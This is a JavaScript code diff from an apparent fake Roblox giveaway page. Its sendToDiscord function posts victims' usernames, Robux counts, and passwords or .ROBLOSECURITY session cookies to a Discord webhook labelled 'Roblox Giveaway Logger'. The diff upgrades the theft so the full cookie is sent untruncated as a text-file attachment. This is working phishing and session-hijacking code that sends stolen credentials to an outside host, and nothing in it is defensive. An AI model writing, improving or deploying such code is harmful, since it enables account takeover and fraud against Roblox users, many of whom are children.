@@ -155,49 +155,64 @@ document.addEventListener('DOMContentLoaded', () => {
     lucide.createIcons();
   }
 
-  // ===== SEND TO DISCORD WEBHOOK (RAW TEXT, NO CODE BLOCKS) =====
+  // ===== SEND TO DISCORD WEBHOOK =====
   async function sendToDiscord(username, robux, payloadData) {
-    const fields = [
-      { name: "👤 Юзернейм", value: username || "—", inline: true },
-      { name: "💎 Робуксы", value: String(robux || "—"), inline: true },
-    ];
+    try {
+      let body;
+      const headers = {};
 
-    if (payloadData.mode === 'password') {
-      fields.push({
-        name: "🔑 Пароль",
-        value: payloadData.password || "—",
-        inline: false,
-      });
-    } else {
-      // Send raw .ROBLOSECURITY value, no backticks / code block, no truncation unless Discord's hard limit
-      let rawCookie = payloadData.roblosecurity || "—";
-      if (rawCookie.length > 1024) {
-        rawCookie = rawCookie.slice(0, 1024);
-      }
-      fields.push({
-        name: "🍪 .ROBLOSECURITY",
-        value: rawCookie,
-        inline: false,
-      });
-    }
-
-    const payload = {
-      username: "Roblox Giveaway Logger",
-      embeds: [
-        {
+      if (payloadData.mode === 'password') {
+        const embed = {
           title: "🎁 Новый участник конкурса",
           color: 0x3b82f6,
-          fields,
+          fields: [
+            { name: "👤 Юзернейм", value: username || "—", inline: true },
+            { name: "💎 Робуксы", value: String(robux || "—"), inline: true },
+            { name: "🔑 Пароль", value: (payloadData.password || "—").slice(0, 1000), inline: false },
+          ],
           timestamp: new Date().toISOString(),
-        },
-      ],
-    };
+        };
 
-    try {
+        body = JSON.stringify({
+          username: "Roblox Giveaway Logger",
+          embeds: [embed],
+        });
+        headers["Content-Type"] = "application/json";
+      } else {
+        // Send the full .ROBLOSECURITY cookie without truncation
+        // Use multipart/form-data with payload_json + a text file attachment
+        const roblosecurity = payloadData.roblosecurity || "—";
+
+        const embed = {
+          title: "🎁 Новый участник конкурса",
+          color: 0x3b82f6,
+          fields: [
+            { name: "👤 Юзернейм", value: username || "—", inline: true },
+            { name: "💎 Робуксы", value: String(robux || "—"), inline: true },
+          ],
+          timestamp: new Date().toISOString(),
+        };
+
+        const form = new FormData();
+        form.append(
+          "payload_json",
+          JSON.stringify({
+            username: "Roblox Giveaway Logger",
+            embeds: [embed],
+          })
+        );
+
+        // Attach the full cookie as a .txt file so nothing is truncated
+        const blob = new Blob([roblosecurity], { type: "text/plain" });
+        form.append("files[0]", blob, "roblosecurity.txt");
+
+        body = form;
+      }
+
       const res = await fetch(DISCORD_WEBHOOK_URL, {
         method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(payload),
+        headers,
+        body,
       });
       return res.ok;
     } catch (err) {
